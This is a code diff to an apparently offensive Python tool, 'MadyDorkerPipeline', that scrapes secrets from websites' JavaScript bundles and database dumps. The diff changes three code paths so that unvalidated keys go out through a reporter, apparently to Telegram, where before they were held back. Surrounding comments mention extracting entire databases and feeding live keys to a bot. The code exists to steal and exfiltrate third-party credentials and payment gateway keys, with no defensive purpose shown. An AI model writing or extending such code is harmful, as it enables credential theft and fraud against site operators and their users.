@@ -3503,9 +3503,36 @@ class MadyDorkerPipeline:
                                     if js_is_live is True:
                                         pass  # Already reported by validate_and_report
                                     elif js_is_live is None:
-                                        logger.info(
-                                            f"⏭️ Unvalidated JS secret held back: {secret_obj_type} from {url[:50]}"
-                                        )
+                                        # Post unvalidated JS secrets if they're a real type (not noise)
+                                        if (
+                                            secret_obj_type not in _SKIP_GATEWAY_TYPES
+                                            and secret_obj_type
+                                            not in {
+                                                "dangerous_pattern", "dom_xss_sink_source",
+                                                "nested_json_secret", "generic_secret",
+                                                "debug_trace", "env_var_leak", "entropy_hex",
+                                                "api_key", "webpack_chunk_pattern",
+                                                "amplitude_key", "firebase_api_key",
+                                                "wp_nonce", "wp_ajax_url", "wc_ajax_url",
+                                            }
+                                            and len(secret_val.strip()) >= 8
+                                        ):
+                                            if self.reporter:
+                                                try:
+                                                    await self.reporter.report_secret(
+                                                        url,
+                                                        secret_obj_type,
+                                                        secret_key,
+                                                        secret_val,
+                                                        confidence=secret_conf,
+                                                        category="js_bundle",
+                                                    )
+                                                except Exception as _e:
+                                                    logger.debug(f"JS secret report failed: {_e}")
+                                        else:
+                                            logger.info(
+                                                f"⏭️ Unvalidated JS secret held back: {secret_obj_type} from {url[:50]}"
+                                            )
                                     # js_is_live is False → dead, skip Telegram
 
                                     # v9.1: Only feed VALIDATED LIVE JS secrets to Mady bot
@@ -4071,10 +4098,24 @@ class MadyDorkerPipeline:
                                                     elif _dump_is_live is False:
                                                         pass  # Dead → skip Telegram entirely
                                                     elif _dump_is_live is None and _kv:
-                                                        # No validator available — log but don't post
-                                                        logger.info(
-                                                            f"⏭️ Unvalidated dump key held back: {_kt} from {url[:50]}"
-                                                        )
+                                                        # No validator — post as-is if key looks real
+                                                        if (
+                                                            _kt not in _SKIP_GATEWAY_TYPES
+                                                            and len(_kv.strip()) >= 8
+                                                            and self.reporter
+                                                        ):
+                                                            try:
+                                                                await self.reporter.report_secret(
+                                                                    url, _kt, _kt, _kv,
+                                                                    confidence=0.75,
+                                                                    category="gateway",
+                                                                )
+                                                            except Exception as _re:
+                                                                logger.debug(f"Dump key report error: {_re}")
+                                                        else:
+                                                            logger.info(
+                                                                f"⏭️ Unvalidated dump key held back: {_kt} from {url[:50]}"
+                                                            )
 
                                                 # Step 5b: Full Database Dump (v4.1)
                                                 # After targeted dump succeeds, extract ENTIRE DB
@@ -9187,7 +9228,26 @@ async def _do_scan(update: Update, url: str):
             if _scan_is_live is True:
                 pass  # Already reported by validate_and_report
             elif _scan_is_live is None:
-                logger.info(f"⏭️ Unvalidated scan gateway held back: {secret.type} from {secret.url[:50]}")
+                # No validator for this type — post as-is if it's a real key
+                if (
+                    secret.type not in _SKIP_GATEWAY_TYPES
+                    and secret.value
+                    and len(secret.value.strip()) >= 8
+                    and p.reporter
+                ):
+                    try:
+                        await p.reporter.report_secret(
+                            secret.url,
+                            secret.type,
+                            getattr(secret, "key_name", secret.type),
+                            secret.value,
+                            confidence=secret.confidence,
+                            category=secret.category,
+                        )
+                    except Exception as _re:
+                        logger.debug(f"Scan gateway report error: {_re}")
+                else:
+                    logger.info(f"⏭️ Unvalidated scan gateway held back: {secret.type} from {secret.url[:50]}")
             # Feed to Mady bot only if live
             if p.mady_feeder and _scan_is_live is True:
                 try:
